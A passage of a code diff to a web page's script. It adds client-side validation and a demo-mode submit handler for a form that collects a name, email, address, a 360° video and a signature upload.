+            reader.readAsDataURL(file);
         }
-    });
-</script>
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            const fullName = document.getElementById('fullName').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const address = document.getElementById('address').value.trim();
+            const agree = document.getElementById('agreeCheckbox').checked;
+
+            if (!fullName) return alert("Please enter your Full Name.");
+            if (!email || !email.includes('@')) return alert("Please enter a valid Email Address.");
+            if (!address) return alert("Please enter your Address.");
+            if (!selectedVideo) return alert("Please upload your 360° video.");
+            if (!selectedSignature) return alert("Please upload your signature.");
+            if (!agree) return alert("Please check the agreement box.");
+
+            loadingOverlay.style.display = 'flex';
+
+            try {
+                if (DEMO_MODE) {
+                    await new Promise(r => setTimeout(r, 1500));
+                    loadingOverlay.style.display = 'none';
+                    alert("DEMO MODE: Form submitted successfully (No data sent).\n\nIn production, this will send the files to your backend.");
+                }
+            } catch (error) {
+                loadingOverlay.style.display = 'none';
+                alert(`Submission failed.\n\nReason: ${error.message}`);
+            }
+        });
+    </script>
 </body>
 </html>
